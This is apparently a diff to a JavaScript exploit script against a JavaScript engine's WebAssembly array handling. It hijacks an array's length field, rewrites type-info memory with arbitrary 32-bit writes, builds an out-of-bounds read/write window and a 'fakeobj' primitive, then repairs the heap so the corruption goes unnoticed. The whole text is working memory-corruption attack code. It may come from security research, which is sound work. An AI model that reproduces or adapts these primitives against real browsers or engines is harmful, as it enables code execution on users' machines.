@@ -137,6 +137,13 @@ if (r32(oB) !== mapB || r32(oB + lenField) !== kHuge) {
   throw new Error('length hijack failed');
 }
 
+// Put the element type back to i8 so that array.get/set use a 1-byte stride (a
+// reference-typed TypeInfo makes them advance 4 bytes per index) and so that GC
+// would never walk the byte payloads as pointers. The enlarged length stays.
+w32(ti + 0x8 - 1, oldElem);
+print('TYPEINFO_RESTORED typeInfoOk=' + (r32(ti + 0x8 - 1) === oldElem) +
+      ' wasmLen=' + x.len_u8(B));
+
 // Stage 4: everything below uses only Wasm get_u8/set_u8 through the window.
 const base = oB + header;
 function tryRead(i) { try { return 'R' + (x.get_u8(B, i) & 0xff); } catch (e) { return 'X'; } }
@@ -184,10 +191,12 @@ const planted = wwrite32(slot0, off(sentinel2) + 1);
 print('STAGE4 fakeobj wrote=' + planted + ' holder[0]===sentinel2 -> ' +
       (holder[0] === sentinel2));
 
-// Stage 5: undo the corruption so the heap stays consistent.
+// Stage 5: undo the corruption so the heap stays consistent. The reference path
+// is needed again for the wide write, so flip, copy and flip back.
 for (let i = 0; i < LEN_SRC; i++) x.set_u8(src, i, 0);
 put32(target, mapB);
 put32(target + lenField, LEN_B);
+w32(ti + 0x8 - 1, refElem);
 x.copy_u8(A, 0, src, 0, n);
 w32(ti + 0x8 - 1, oldElem);
 print('STAGE5 mapOk=' + (r32(oB) === mapB) +
